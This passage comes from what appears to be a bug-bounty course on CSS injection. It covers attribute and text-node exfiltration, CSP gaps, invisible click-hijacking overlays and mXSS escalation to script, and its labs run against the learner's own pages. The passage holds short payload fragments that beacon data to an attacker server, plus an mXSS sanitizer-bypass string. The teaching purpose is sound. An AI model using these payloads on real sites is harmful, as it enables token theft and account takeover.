+    <li><b>Head vs body</b> <span class="chip labobs">lab-observed</span>: injected in <code>&lt;body&gt;</code>, Chromium 154 applied level-0 rules immediately, so the chain progresses. In <code>&lt;head&gt;</code>, rendering waited for every import, so it stalls.</li>
+    <li><b>Firefox</b> <span class="chip unv">unverified</span>: Bentkowski (2020) needed one <code>&lt;style&gt;</code> per import plus HTTP/2. A 2026 headless test wasn't progressive. Re-test in a windowed Firefox.</li>
+    <li><b>Speed-up:</b> test prefix (<code>^=</code>) and suffix (<code>$=</code>) in the same round.</li>
+  </ul>
+
+  <h3>Method C: blind CSS exfiltration (Heyes, 2023)</h3>
+  <p>For pages whose structure you don't know: every probe is <code>html:has(&lt;el&gt;[attr^="…"])</code>, so the fetch always lands on the root, and <code>:not()</code> excludes values already found. Tool: <a href="https://github.com/hackvertor/blind-css-exfiltration">hackvertor/blind-css-exfiltration</a>. It needs <code>@import</code> to your host.</p>
+
+  <h3>Method D: one sheet, no <code>@import</code> (n-grams)</h3>
+  <figure class="fig"><div class="sv">
+  <svg viewBox="0 0 780 222" role="img" aria-label="Overlapping three-character fragments leaked by contains selectors are aligned by their overlaps to rebuild the full token 9f3a1c">
+    <text class="m sans" x="10" y="70">leaked fragments</text>
+    <text class="m sans s11" x="10" y="86">(each from one *= rule)</text>
+    <text class="m sans" x="10" y="201">stitched token</text>
+    <rect class="atk" x="200" y="20" width="36" height="28" rx="3"/><text class="rt" x="218" y="39" text-anchor="middle">9</text>
+    <rect class="atk" x="242" y="20" width="36" height="28" rx="3"/><text class="rt" x="260" y="39" text-anchor="middle">f</text>
+    <rect class="atk" x="284" y="20" width="36" height="28" rx="3"/><text class="rt" x="302" y="39" text-anchor="middle">3</text>
+    <rect class="atk" x="242" y="56" width="36" height="28" rx="3"/><text class="rt" x="260" y="75" text-anchor="middle">f</text>
+    <rect class="atk" x="284" y="56" width="36" height="28" rx="3"/><text class="rt" x="302" y="75" text-anchor="middle">3</text>
+    <rect class="atk" x="326" y="56" width="36" height="28" rx="3"/><text class="rt" x="344" y="75" text-anchor="middle">a</text>
+    <rect class="atk" x="284" y="92" width="36" height="28" rx="3"/><text class="rt" x="302" y="111" text-anchor="middle">3</text>
+    <rect class="atk" x="326" y="92" width="36" height="28" rx="3"/><text class="rt" x="344" y="111" text-anchor="middle">a</text>
+    <rect class="atk" x="368" y="92" width="36" height="28" rx="3"/><text class="rt" x="386" y="111" text-anchor="middle">1</text>
+    <rect class="atk" x="326" y="128" width="36" height="28" rx="3"/><text class="rt" x="344" y="147" text-anchor="middle">a</text>
+    <rect class="atk" x="368" y="128" width="36" height="28" rx="3"/><text class="rt" x="386" y="147" text-anchor="middle">1</text>
+    <rect class="atk" x="410" y="128" width="36" height="28" rx="3"/><text class="rt" x="428" y="147" text-anchor="middle">c</text>
+    <text class="m s11" x="470" y="38">*="9f3"</text>
+    <text class="m s11" x="470" y="74">*="f3a"</text>
+    <text class="m s11" x="470" y="110">*="3a1"</text>
+    <text class="m s11" x="470" y="146">*="a1c"</text>
+    <rect class="bx" x="200" y="180" width="36" height="32" rx="3"/><text class="t b s13" x="218" y="201" text-anchor="middle">9</text>
+    <rect class="bx" x="242" y="180" width="36" height="32" rx="3"/><text class="t b s13" x="260" y="201" text-anchor="middle">f</text>
+    <rect class="bx" x="284" y="180" width="36" height="32" rx="3"/><text class="t b s13" x="302" y="201" text-anchor="middle">3</text>
+    <rect class="bx" x="326" y="180" width="36" height="32" rx="3"/><text class="t b s13" x="344" y="201" text-anchor="middle">a</text>
+    <rect class="bx" x="368" y="180" width="36" height="32" rx="3"/><text class="t b s13" x="386" y="201" text-anchor="middle">1</text>
+    <rect class="bx" x="410" y="180" width="36" height="32" rx="3"/><text class="t b s13" x="428" y="201" text-anchor="middle">c</text>
+    <text class="m sans s11" x="470" y="201">overlaps fix the order</text>
+  </svg></div>
+  <figcaption><b>No server conversation needed.</b> One stylesheet carries a <code>*=</code> rule for every possible fragment. The fragments that fire are aligned by their overlaps, so each one shares two characters with the next, and the server rebuilds the token. A <code>^=</code> rule tells you which fragment comes first.</figcaption></figure>
+
+  <div class="case"><div class="hd"><b>GitLab · Mermaid themeCSS → CSRF token</b><span class="src"><a href="https://gitlab.com/gitlab-org/gitlab/-/issues/347523">gitlab#347523</a> (H1 #1411518)</span><span class="chip pay">accepted, severity::3</span></div>
+    <p>CSP blocked <code>@import</code>, so the payload carried <b>63,064 precomputed rules</b> (trigram, bigram and prefix selectors on <code>&lt;meta name=csrf-token&gt;</code>), all feeding one <code>background-image</code>. The server rebuilt the token and replayed CSRF as the victim. An earlier reporter (#1212822) had stopped at "only a few characters leak".</p></div>
+  <p>The 2026 refinement, Alex Craig's "<a href="https://portswigger.net/research/smashing-the-token-limit">Smashing the token limit</a>", reports about 1.33 MB of CSS for a 12-hex token with one candidate in roughly 99% of trials. 0CTF 2023 "newdiary" is the CTF version.</p>
+
+  <h3>Bonus: numeric leaks with <code>attr()</code> <span class="chip labobs">lab-observed</span></h3>
+  <p>The <code>attr()</code> safety rule only blocks <b>URLs</b> built from attribute values, not layout. Locally, <code>attr(data-uid type(&lt;number&gt;))</code> → <code>width</code>, read back by a ladder of <code>@container (width &gt;= N)</code> rules each holding a <em>literal</em> <code>url()</code>, leaked a number's range in one load in Chromium, Chrome and Firefox. This comes from this course's research pass and isn't published elsewhere: verify it before relying on it.</p>
+
+  <div class="lab"><div class="hd">Your turn<span>90 min</span></div>
+    <ol>
+      <li>Read d0nut's "<a href="https://d0nut.medium.com/better-exfiltration-via-html-injection-31c72a2dae8b">Better Exfiltration via HTML Injection</a>". In your words, write why the server must <em>hold</em> the next import open.</li>
+      <li>Clone <a href="https://github.com/PortSwigger/css-exfiltration">PortSwigger/css-exfiltration</a> and run its <code>steal-attribute-values</code> PoC against your own <code>play.html</code>.</li>
+      <li>Move <code>&lt;style&gt;@import</code> from <code>&lt;head&gt;</code> to <code>&lt;body&gt;</code> and compare request timing in the Network tab.</li>
+      <li>Solve 0CTF 2023 "newdiary" from the write-ups (Module 22).</li>
+    </ol>
+  </div>
+</section>
+
+<!-- ============================================================ 14 -->
+<section class="mod" id="a7">
+  <span class="eyebrow">@font-face { unicode-range: U+0045; src: url(//c/E) }</span>
+  <h2><span class="num">14</span>Exfil III: text nodes</h2>
+  <p class="goal">Selectors can't read text. Fonts can. This is the advanced tier: rarely needed, but it decides findings in webmail and on pages that keep tokens in inline <code>&lt;script&gt;</code>.</p>
+
+  <figure class="fig"><div class="sv">
+  <svg viewBox="0 0 780 204" role="img" aria-label="The text HELLO is styled with a font family made of one face per letter; only the faces for letters present, E H L O, are downloaded, revealing the set of characters but not their order">
+    <defs>
+      <marker id="m16" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse"><path d="M0,0L10,5L0,10z" fill="#3A3F47"/></marker>
+      <marker id="m16r" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse"><path d="M0,0L10,5L0,10z" fill="#B03A2E"/></marker>
+    </defs>
+    <text class="m sans s11" x="10" y="60">secret text on the page</text>
+    <rect class="bx" x="10" y="70" width="34" height="40" rx="3"/><text class="t b s15" x="27" y="96" text-anchor="middle">H</text>
+    <rect class="bx" x="48" y="70" width="34" height="40" rx="3"/><text class="t b s15" x="65" y="96" text-anchor="middle">E</text>
+    <rect class="bx" x="86" y="70" width="34" height="40" rx="3"/><text class="t b s15" x="103" y="96" text-anchor="middle">L</text>
+    <rect class="bx" x="124" y="70" width="34" height="40" rx="3"/><text class="t b s15" x="141" y="96" text-anchor="middle">L</text>
+    <rect class="bx" x="162" y="70" width="34" height="40" rx="3"/><text class="t b s15" x="179" y="96" text-anchor="middle">O</text>
+    <line class="ln" x1="200" y1="90" x2="256" y2="90" marker-end="url(#m16)"/>
+    <text class="m s11" x="228" y="80" text-anchor="middle">font: f</text>
+    <rect class="bg" x="260" y="18" width="200" height="24" rx="3"/><text class="m" x="270" y="34">face A · U+0041 → /A</text>
+    <rect class="atk" x="260" y="48" width="200" height="24" rx="3"/><text class="rt" x="270" y="64">face E · U+0045 → /E</text>
+    <rect class="atk" x="260" y="78" width="200" height="24" rx="3"/><text class="rt" x="270" y="94">face H · U+0048 → /H</text>
+    <rect class="atk" x="260" y="108" width="200" height="24" rx="3"/><text class="rt" x="270" y="124">face L · U+004C → /L</text>
+    <rect class="atk" x="260" y="138" width="200" height="24" rx="3"/><text class="rt" x="270" y="154">face O · U+004F → /O</text>
+    <rect class="bg" x="260" y="168" width="200" height="24" rx="3"/><text class="m" x="270" y="184">face Z · U+005A → /Z</text>
+    <text class="m sans s11" x="470" y="34">not used → not fetched</text>
+    <text class="m sans s11" x="470" y="184">not used → not fetched</text>
+    <line class="atkline" x1="460" y1="60" x2="598" y2="90" marker-end="url(#m16r)"/>
+    <line class="atkline" x1="460" y1="90" x2="598" y2="96" marker-end="url(#m16r)"/>
+    <line class="atkline" x1="460" y1="120" x2="598" y2="102" marker-end="url(#m16r)"/>
+    <line class="atkline" x1="460" y1="150" x2="598" y2="108" marker-end="url(#m16r)"/>
+    <rect class="atk" x="600" y="70" width="170" height="56" rx="4"/>
+    <text class="rt sans b" x="685" y="92" text-anchor="middle">your server</text>
+    <text class="rt" x="685" y="112" text-anchor="middle">got: E H L O</text>
+  </svg></div>
+  <figcaption><b>unicode-range (Masato Kinugawa, 2015).</b> The browser downloads a font face only when the text contains a character in that face's range. You learn the <em>set</em> of characters (E, H, L, O), not their order, and not that L appears twice. The later techniques below solve order and repeats.</figcaption></figure>
+
+  <div class="tbl"><table>
+    <thead><tr><th>Technique</th><th>Leaks</th><th>Needs</th><th>Status</th></tr></thead>
+    <tbody>
+      <tr><td><b>unicode-range</b> (Kinugawa, 2015)</td><td>Which characters are present</td><td><code>@font-face</code> per char; <code>font-src</code> to you</td><td><span class="chip works">works</span> every engine (Chromium WontFix)</td></tr>
+      <tr><td><b>Ligatures + scrollbar</b> (Bentkowski, 2017)</td><td>Full text, by growing a known prefix</td><td>custom font with a huge ligature; a styled scrollbar as the signal</td><td><span class="chip works">works</span> Chromium/Safari</td></tr>
+      <tr><td><b>fontleak</b> (Dragos Albastroiu, 2025)</td><td>Full text, fast (author: ~2,400 chars in ~7 min)</td><td>contextual fonts + <code>@container</code> width oracle</td><td><span class="chip works">works</span> Chrome, Firefox, Safari per author</td></tr>
+      <tr><td><b>Bench Press</b> (Paul Gerste, 2024)</td><td>Full text, handles repeats</td><td><b>no remote fonts, no <code>@import</code></b>: local fonts + height measurement</td><td>Chrome-only at publication; others <span class="chip unv">unverified</span></td></tr>
+      <tr><td><b>Styled to Steal</b> (CISPA, CCS 2025)</td><td>Decrypted email text, ~2 bytes/s</td><td>container queries + lazy fonts + ligatures</td><td>Thunderbird fixed (CVE-2026-0818)</td></tr>
+    </tbody>
+  </table></div>
+  <p><b>When it matters in bounty:</b> inline <code>&lt;script&gt;</code> JSON holding tokens (make it drawable with <code>script{display:block}</code>), webmail where the secret is message text, and any page where the token is text rather than an attribute.</p>
+
+  <div class="lab"><div class="hd">Your turn<span>60 min</span></div>
+    <ol>
+      <li>In <code>play.html</code>, add <code>&lt;p id="s"&gt;HELLO&lt;/p&gt;</code>, then five <code>@font-face</code> rules for H, E, L, O and Z, each pointing at <code>/font-X</code> on your <code>http.server</code>, and <code>#s{font-family:f}</code>. Confirm Z never arrives.</li>
+      <li>Run <a href="https://github.com/adrgs/fontleak">fontleak</a> from its Docker image against a local page you wrote with a dummy secret in a <code>&lt;script&gt;</code>. Time it.</li>
+      <li>Read the <a href="https://blog.pspaul.de/posts/bench-press-leaking-text-nodes-with-css/">Bench Press write-up</a> and list the CSS features it chains.</li>
+    </ol>
+  </div>
+</section>
+
+<!-- ============================================================ 15 -->
+<section class="mod" id="a8">
+  <span class="eyebrow">[style*="url("] { /* one element, no selectors */ }</span>
+  <h2><span class="num">15</span>Style-attribute-only injection</h2>
+  <p class="goal">The most common real-world shape, and the one most often oversold. Know exactly what it can and can't do.</p>
+
+  <div class="tbl"><table>
+    <thead><tr><th>Can do</th><th>Cannot do</th></tr></thead>
+    <tbody>
+      <tr><td>Style that one element: <code>position:fixed; inset:0; z-index:…</code> → full-window overlay</td><td>Select any other element</td></tr>
+      <tr><td>Fire a request: <code>background:url(//c/)</code> → visit / IP / user-agent beacon</td><td><code>@import</code>, <code>@font-face</code>, <code>@container</code></td></tr>
+      <tr><td>If the element is a link or button, stretch it over the page so any click activates it</td><td>Leak another element's attribute</td></tr>
+      <tr><td>Break the quote and become HTML attribute injection, if <code>"</code> survives</td><td>Leak its <b>own</b> attribute with <code>attr()</code> + <code>if()</code>: <span class="chip dead">dead</span>, see below</td></tr>
+    </tbody>
+  </table></div>
+
+  <div class="case"><div class="hd"><b>Inline Style Exfiltration: published 2025, blocked now</b><span class="src">PortSwigger, Heyes, 2025-08-26</span><span class="chip dead">dead in tested Chrome</span></div>
+    <p>The technique read the element's own attribute with <code>attr()</code>, compared it with <code>if()</code>, and loaded a different image per value. CSS Values 5 now marks anything derived from <code>attr()</code> as <em>tainted</em>, and a tainted value used in a URL invalidates the declaration. In Chrome 151, Chrome 152 and Chromium 154 the original payload produced no request, while a control with a literal value did. Your KB's own Chromium 151 check agrees. HackTricks still lists it as working, so don't put it in a report without a request in your target browser.</p></div>
+
+  <h3>How the paid ones escalated</h3>
+  <ul>
+    <li><b>Overlay as the bug:</b> phpBB BBCode → <code>position:fixed</code> (Medium, CVE-2019-16108); Rocket.Chat avatar <code>url()</code> breakout → overlay (<a href="https://hackerone.com/reports/1031613">#1031613</a>, Medium 4.3); Misskey CVE-2025-46340.</li>
+    <li><b>Overlay as click-delivery:</b> if the element is a link or control, stretch it over the window (Module 16).</li>
+    <li><b>Breaking a product promise:</b> in webmail, a beacon that bypasses "block remote images" is the bug (Roundcube, Medium).</li>
+  </ul>
+</section>
+
+<!-- ============================================================ 16 -->
+<section class="mod" id="a9">
+  <span class="eyebrow">.danger-btn::before { content:""; position:fixed; inset:0 }</span>
+  <h2><span class="num">16</span>UI impact that pays</h2>
+  <p class="goal">"Phishing overlay" gets Low. "Any click anywhere performs a state-changing action as the victim" gets High. It's the same CSS with a different target.</p>
+
+  <figure class="fig"><div class="sv">
+  <svg viewBox="0 0 780 180" role="img" aria-label="An invisible full-page link sits above the real page; the victim's click lands on it and triggers the application's own action, which runs as the victim">
+    <defs>
+      <marker id="m17" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse"><path d="M0,0L10,5L0,10z" fill="#3A3F47"/></marker>
+      <marker id="m17r" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse"><path d="M0,0L10,5L0,10z" fill="#B03A2E"/></marker>
+    </defs>
+    <line class="ln" x1="300" y1="6" x2="300" y2="56" marker-end="url(#m17)"/>
+    <text class="t sans s11" x="312" y="26">victim clicks anywhere</text>
+    <polygon class="atk dash" points="140,60 540,60 500,104 100,104"/>
+    <text class="rt sans" x="320" y="87" text-anchor="middle">invisible link over the whole page (top z-index)</text>
+    <polygon class="bg" points="140,124 540,124 500,168 100,168"/>
+    <text class="t sans" x="320" y="151" text-anchor="middle">the real page the victim thinks they're clicking</text>
+    <line class="atkline" x1="522" y1="82" x2="578" y2="82" marker-end="url(#m17r)"/>
+    <rect class="bx" x="580" y="60" width="190" height="44" rx="4"/>
+    <text class="t sans" x="675" y="78" text-anchor="middle">the app's own action</text>
+    <text class="m s11" x="675" y="94" text-anchor="middle">e.g. POST /set-password</text>
+    <line class="atkline" x1="675" y1="104" x2="675" y2="128" marker-end="url(#m17r)"/>
+    <rect class="atk" x="580" y="130" width="190" height="38" rx="4"/>
+    <text class="rt sans b" x="675" y="154" text-anchor="middle">runs as the victim</text>
+  </svg></div>
+  <figcaption><b>Click-delivery, the pattern behind GitLab's $8,690 reports.</b> The overlay is not a fake login form. It is a real control of the app (or a script gadget the app already ships), stretched invisibly over the page. Wherever the victim clicks, the app performs that action with the victim's session.</figcaption></figure>
+
+  <div class="case"><div class="hd"><b>GitLab · Jira issue title → account takeover</b><span class="src"><a href="https://hackerone.com/reports/1533976">#1533976</a> · CVE-2022-1940</span><span class="chip pay">High 7.7 · $8,690</span></div>
+    <p>HTML landed in a Jira-integration issue title. CSS stretched transparent links over the page so any click hit a form-POST gadget in GitLab's own code, which set a password on an OAuth-only account and created an admin. CSP <code>style-src 'self'</code> was satisfied by <code>@import</code>-ing a <b>same-origin CI artifact .css</b>. Sibling report <a href="https://hackerone.com/reports/1409788">#1409788</a> (Jupyter) paid the same with a transparent full-page button.</p></div>
+
+  <div class="tbl"><table>
+    <thead><tr><th>Primitive</th><th>Mechanism</th><th>Source</th></tr></thead>
+    <tbody>
+      <tr><td>Click-delivery overlay</td><td>Transparent <code>position:fixed;inset:0</code> element that <em>is</em> the action</td><td>GitLab #1533976, #1409788; Tuta GHSA-24v3-254g-jv85</td></tr>
+      <tr><td><b>CSS hotwiring</b></td><td>Stretch a <b>trusted control's</b> <code>::before</code> over the window. A pseudo-element counts as part of its element for clicks, so a click anywhere activates that control. <code>content</code> must be set</td><td>Heyes 2026</td></tr>
+      <tr><td>Hide all but one</td><td>Hide everything except the email-change button, then relabel it with <code>::before</code></td><td>dani3l retelling ($1,150, secondhand <span class="chip unv">unverified</span>)</td></tr>
+      <tr><td>Content forgery</td><td><code>font-size:0</code> on real text + <code>::after{content:"…"}</code>, scoped to one user via <code>[data-username=…]</code></td><td>Rocket.Chat #1401268 (High); Shopify #1087122 ($900 forged quantity); Monero #3679471 (fake "verified" badge)</td></tr>
+      <tr><td><code>&lt;label for=ID&gt;</code></td><td>(HTML) a label in untrusted content activates a trusted control with that id</td><td>Heyes 2026 (Outlook)</td></tr>
+    </tbody>
+  </table></div>
+
+  <div class="rule"><p><b>Framing rule.</b> Never write "phishing": Shopify's report moved to Attack Complexity: High on that word. Write "a victim who clicks anywhere on the page performs <em>[action]</em> as themselves", then show the action happening on video with two test accounts.</p></div>
+
+  <div class="lab"><div class="hd">Your turn<span>45 min</span></div>
+    <ol>
+      <li>Do PortSwigger's <a href="https://portswigger.net/web-security/clickjacking/lab-basic-csrf-protected">Basic clickjacking with CSRF token protection</a> lab (the cross-site version).</li>
+      <li>In <code>play.html</code>, change the button to <code>&lt;button type="button" onclick="alert('saved')"&gt;</code>, then add <code>button::before{content:"";position:fixed;inset:0}</code>. Click empty space: the alert fires. That's hotwiring.</li>
+      <li>Forge a message: add <code>&lt;p data-user="alice"&gt;hi&lt;/p&gt;</code> and replace its text using only CSS.</li>
+      <li>Write the impact sentence for each, following the framing rule.</li>
+    </ol>
+  </div>
+</section>
+
+<!-- ============================================================ 17 -->
+<section class="mod" id="a10">
+  <span class="eyebrow">Content-Security-Policy: img-src 'self'; font-src *</span>
+  <h2><span class="num">17</span>CSP: what blocks what</h2>
+  <p class="goal">Read the policy before you claim exfil, then use the gaps. Most policies leave CSS wide open.</p>
+  <p><b>CSP</b> (Content-Security-Policy) is a response header in which the site lists what the page is allowed to load and from where. Each kind of resource has its own <b>directive</b>.</p>
+
+  <figure class="fig"><div class="sv">
+  <svg viewBox="0 0 800 300" role="img" aria-label="Each CSS primitive passes through its own CSP directive: style-src-elem and style-src-attr decide whether CSS applies; style-src-elem, img-src and font-src decide whether requests reach your server; overlays make no request; connect-src is never consulted">
+    <defs>
+      <marker id="m18" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse"><path d="M0,0L10,5L0,10z" fill="#3A3F47"/></marker>
+      <marker id="m18r" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse"><path d="M0,0L10,5L0,10z" fill="#B03A2E"/></marker>
+    </defs>
+    <text class="m sans s11 b" x="10" y="12">YOUR CSS</text>
+    <text class="m sans s11 b" x="290" y="12">CSP DIRECTIVE (GATE)</text>
+    <rect class="bx" x="10" y="20" width="230" height="30" rx="4"/><text class="rt" x="20" y="40">&lt;style&gt;…&lt;/style&gt;</text>
+    <rect class="bx" x="10" y="60" width="230" height="30" rx="4"/><text class="rt" x="20" y="80">style="…"</text>
+    <rect class="bx" x="10" y="100" width="230" height="30" rx="4"/><text class="rt" x="20" y="120">@import url(//you/x.css)</text>
+    <rect class="bx" x="10" y="140" width="230" height="30" rx="4"/><text class="rt" x="20" y="160">background:url(//you/x)</text>
+    <rect class="bx" x="10" y="180" width="230" height="30" rx="4"/><text class="rt" x="20" y="200">@font-face{src:url(//you/f)}</text>
+    <rect class="bx" x="10" y="220" width="230" height="30" rx="4"/><text class="rt" x="20" y="240">overlay / forged text</text>
+    <line class="ln" x1="240" y1="35" x2="288" y2="35" marker-end="url(#m18)"/>
+    <line class="ln" x1="240" y1="75" x2="288" y2="75" marker-end="url(#m18)"/>
+    <line class="ln" x1="240" y1="115" x2="288" y2="115" marker-end="url(#m18)"/>
+    <line class="ln" x1="240" y1="155" x2="288" y2="155" marker-end="url(#m18)"/>
+    <line class="ln" x1="240" y1="195" x2="288" y2="195" marker-end="url(#m18)"/>
+    <rect class="gr" x="290" y="20" width="180" height="30" rx="4"/><text class="t" x="300" y="40">style-src-elem</text>
+    <rect class="gr" x="290" y="60" width="180" height="30" rx="4"/><text class="t" x="300" y="80">style-src-attr</text>
+    <rect class="gr" x="290" y="100" width="180" height="30" rx="4"/><text class="t" x="300" y="120">style-src-elem (host)</text>
+    <rect class="gr" x="290" y="140" width="180" height="30" rx="4"/><text class="t" x="300" y="160">img-src</text>
+    <rect class="gr" x="290" y="180" width="180" height="30" rx="4"/><text class="t" x="300" y="200">font-src</text>
+    <text class="m sans s11" x="480" y="40">may this CSS apply at all?</text>
+    <text class="m sans s11" x="480" y="80">may this CSS apply at all?</text>
+    <text class="m sans s11" x="290" y="240">no request: only the first two gates can stop it</text>
+    <line class="atkline" x1="470" y1="115" x2="638" y2="132" marker-end="url(#m18r)"/>
+    <line class="atkline" x1="470" y1="155" x2="638" y2="155" marker-end="url(#m18r)"/>
+    <line class="atkline" x1="470" y1="195" x2="638" y2="178" marker-end="url(#m18r)"/>
+    <rect class="atk" x="640" y="110" width="150" height="90" rx="4"/>
+    <text class="rt sans b" x="715" y="150" text-anchor="middle">your server</text>
+    <text class="rt sans s11" x="715" y="168" text-anchor="middle">(the leak)</text>
+    <rect class="gr dash" x="290" y="262" width="180" height="30" rx="4"/><text class="m" x="300" y="282">connect-src</text>
+    <line class="lnl" x1="296" y1="277" x2="464" y2="277"/>
+    <text class="m sans s11" x="480" y="282">never consulted for CSS</text>
+  </svg></div>
+  <figcaption><b>Each CSS primitive has its own gate.</b> The first two gates decide whether your CSS applies at all; the next three decide whether a request reaches you. Fallbacks: <code>style-src-elem</code>/<code>-attr</code> → <code>style-src</code> → <code>default-src</code>, and <code>img-src</code>/<code>font-src</code> → <code>default-src</code>.</figcaption></figure>
+
+  <ul>
+    <li><b>"Strict CSP" (nonce + <code>strict-dynamic</code>) restricts scripts only.</b> Styles, images and fonts stay open unless their own directives are set. The Web Almanac 2024 found <code>style-src</code> in only about 12–13% of CSPs.</li>
+    <li><b>Trusted Types has no style type</b> (TrustedHTML, TrustedScript and TrustedScriptURL only), so a policy that runs DOMPurify still lets <code>&lt;style&gt;</code> through.</li>
+    <li><b>Nonces don't apply to <code>style=""</code>.</b> Attributes need <code>'unsafe-inline'</code>.</li>
+    <li><b>Redirects don't escape the host allowlist.</b> CSP ignores the <em>path</em> after a redirect, but every hop's host must still be allowed.</li>
+    <li><b>JS <code>el.style.x = …</code> isn't checked by CSP</b> (MDN). The URL it loads still is.</li>
+  </ul>
+
+  <h3>When the direct path is blocked</h3>
+  <div class="tbl"><table>
+    <thead><tr><th>Situation</th><th>Escape route</th><th>Proof it works</th></tr></thead>
+    <tbody>
+      <tr><td><code>style-src 'self'</code></td><td><code>@import</code> a same-origin file you control: CI artifact, upload, raw file host, or quirks-mode HTML loaded as CSS</td><td>GitLab #1533976; Swagger UI CVE-2019-17495; ASIS 2025 "pure-leak"</td></tr>
+      <tr><td><code>@import</code> blocked, images allowed</td><td>n-gram single sheet (Module 13)</td><td>GitLab #347523</td></tr>
+      <tr><td><code>img-src</code> locked, <code>font-src</code> looser</td><td><code>@font-face{src:url(//c/a)}</code> applied via <code>input[value^=a]{font-family:x}</code> (needs drawn text)</td><td><span class="chip labobs">lab-observed</span>; Jorian Woltjer's notes</td></tr>
+      <tr><td>Only allow-listed third parties</td><td>an allowed host that logs URLs you can read</td><td>HackerOne #199779 (Low). <b>The old Google Analytics <code>collect</code> sink died 2023-07-01</b>; a GA4 equivalent is <span class="chip unv">unverified</span></td></tr>
+      <tr><td>Nothing external at all</td><td>UI primitives (Module 16), or Heyes' digit-count trick where the victim's next click carries the data</td><td>Heyes 2026</td></tr>
+    </tbody>
+  </table></div>
+</section>
+
+<!-- ============================================================ 18 -->
+<section class="mod" id="a11">
+  <span class="eyebrow">&lt;/style&gt; ends here</span>
+  <h2><span class="num">18</span>Escalating to script</h2>
+  <p class="goal">Some CSS sinks are a doorway to XSS. Check these before you settle for a CSS finding.</p>
+
+  <figure class="fig"><div class="sv">
+  <svg viewBox="0 0 800 262" role="img" aria-label="The same bytes parsed twice: on the sanitizer's parse, inside SVG, the img is only text inside an attribute; on the browser's second parse, style is HTML raw text that closes early, and the img becomes a real element">
+    <text class="m sans s11" x="10" y="20">the same bytes, parsed twice</text>
+    <rect class="atk" x="10" y="28" width="780" height="30" rx="4"/>
+    <text class="rt" x="400" y="48" text-anchor="middle">&lt;svg&gt;&lt;/p&gt;&lt;style&gt;&lt;a id="&lt;/style&gt;&lt;img src=x onerror=…&gt;"&gt;</text>
+    <rect class="bg" x="10" y="76" width="380" height="176" rx="6"/>
+    <text class="t sans b" x="20" y="96">pass 1: the sanitizer's parse</text>
+    <line class="ln" x1="65" y1="136" x2="100" y2="152"/>
+    <line class="ln" x1="115" y1="178" x2="140" y2="194"/>
+    <rect class="bx" x="30" y="110" width="70" height="26" rx="4"/><text class="t" x="65" y="128" text-anchor="middle">svg</text>
+    <rect class="bx" x="60" y="152" width="110" height="26" rx="4"/><text class="t" x="115" y="170" text-anchor="middle">style (SVG)</text>
+    <rect class="bx" x="90" y="194" width="280" height="26" rx="4"/><text class="t s11" x="230" y="212" text-anchor="middle">a  id="&lt;/style&gt;&lt;img …&gt;"</text>
+    <text class="m sans s11" x="20" y="242">img is only text inside an attribute → judged safe</text>
+    <rect class="bg" x="410" y="76" width="380" height="176" rx="6"/>
+    <text class="t sans b" x="420" y="96">pass 2: the browser parses the output</text>
+    <line class="ln" x1="505" y1="136" x2="520" y2="152"/>
+    <rect class="bx" x="430" y="110" width="150" height="26" rx="4"/><text class="t" x="505" y="128" text-anchor="middle">style (HTML)</text>
+    <rect class="bg dash" x="460" y="152" width="150" height="26" rx="4"/><text class="t s11" x="535" y="170" text-anchor="middle">"&lt;a id="</text>
+    <text class="m sans s11" x="620" y="170">raw text, ends at &lt;/style&gt;</text>
+    <rect class="atk" x="430" y="194" width="240" height="26" rx="4"/><text class="rt s11" x="550" y="212" text-anchor="middle">img onerror=… (a real element)</text>
+    <text class="m sans s11" x="420" y="242">style is HTML here, so it closes early → script</text>
+  </svg></div>
+  <figcaption><b>Why sanitizers that allow <code>&lt;style&gt;</code> plus SVG/MathML keep breaking</b> (DOMPurify CVE-2019-16728). Inside SVG, <code>&lt;style&gt;</code> is a normal element, so the dangerous-looking text is just an attribute value. The first parse also turned <code>&lt;/p&gt;</code> into an empty <code>&lt;p&gt;&lt;/p&gt;</code> inside the SVG. When the sanitized output is parsed again, that <code>&lt;p&gt;</code> forces the parser out of SVG, so <code>&lt;style&gt;</code> becomes HTML raw text, ends at the hidden <code>&lt;/style&gt;</code>, and the <code>img</code> becomes real. The exact trigger differs per CVE; the namespace flip is the constant.</figcaption></figure>
+
+  <div class="tbl"><table>
+    <thead><tr><th>Path</th><th>How</th><th>Real cases</th></tr></thead>
+    <tbody>
+      <tr><td><code>&lt;/style&gt;</code> breakout</td><td>Input inside <code>&lt;style&gt;</code> where <code>&lt;</code> isn't encoded</td><td>ApostropheCMS CVE-2026-33889 (stored XSS for every visitor)</td></tr>
+      <tr><td>Sanitizer allows <code>style</code> + SVG/MathML</td><td>The namespace flip in the drawing above (mXSS)</td><td>Rails CVE-2022-23519, CVE-2024-53985–89 (IBB paid $2,400 twice); DOMPurify CVE-2019-16728, CVE-2020-26870; Proton Mail ($750)</td></tr>
+      <tr><td>Sanitizer allows <code>style</code> + <code>select</code>/<code>noscript</code></td><td>Different content models</td><td>Rails CVE-2022-32209; OWASP Java CVE-2021-42575, CVE-2025-66021</td></tr>
+      <tr><td>Raw-text end-tag variants</td><td><code>&lt;/style\t&gt;</code></td><td>TYPO3 CVE-2026-47344</td></tr>
+      <tr><td>Preprocessors are code</td><td>A "custom CSS" box backed by Less can run JS</td><td>Kibana <a href="https://hackerone.com/reports/858874">#858874</a> (High)</td></tr>
+      <tr><td>Colour field → attribute breakout</td><td>A value meant for CSS lands in an attribute</td><td>GitLab label colour <a href="https://hackerone.com/reports/1665658">#1665658</a> (High)</td></tr>
+      <tr><td>CSS leaks the key to script</td><td>Leak a meta-CSP nonce or a <code>blob:</code> URL, then load allowed script</td><td>Proton Mail (<code>cross-fade()</code> + selectors leaked a blob UUID); meta-CSP nonce + disk cache (Woltjer)</td></tr>
+    </tbody>
+  </table></div>
+
+  <h3>Legacy CSS-to-JS: recognize it, don't report it</h3>
